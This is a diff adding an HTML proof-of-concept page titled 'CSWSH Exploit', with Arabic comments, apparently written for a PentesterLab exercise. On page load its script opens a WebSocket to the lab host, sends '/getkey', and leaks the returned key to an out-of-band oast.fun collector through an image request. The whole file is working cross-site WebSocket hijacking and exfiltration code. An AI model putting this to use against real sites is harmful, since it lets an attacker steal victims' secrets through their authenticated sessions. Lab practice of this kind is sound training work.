@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSWSH Exploit</title>
+</head>
+<body>
+    <h1>جاري الحصول على المفتاح...</h1>
+    <script>
+        // استبدل بـ URL WebSocket الخاص بك من PentesterLab
+        const wsUrl = 'ws://ptl-59f8130f79e6-20945064f918.libcurl.me';
+        
+        const ws = new WebSocket(wsUrl);
+        
+        ws.onopen = function() {
+            console.log('تم الاتصال بنجاح');
+            // إرسال أمر الحصول على المفتاح
+            ws.send('/getkey');
+        };
+        
+        ws.onmessage = function(event) {
+            const key = event.data;
+            console.log('المفتاح: ' + key);
+            
+            // تسريب المفتاح إلى خادمك (استبدل بـ IP خادمك)
+            const img = new Image();
+            img.src = 'http://mzwxhixvysqfbphiafqia91vrcieu59rt.oast.fun/leak?key=' + encodeURIComponent(key);
+            
+            // عرض المفتاح في الصفحة أيضاً
+            document.body.innerHTML += '<h2>المفتاح: ' + key + '</h2>';
+        };
+        
+        ws.onerror = function(error) {
+            console.error('خطأ في الاتصال:', error);
+        };
+    </script>
+</body>
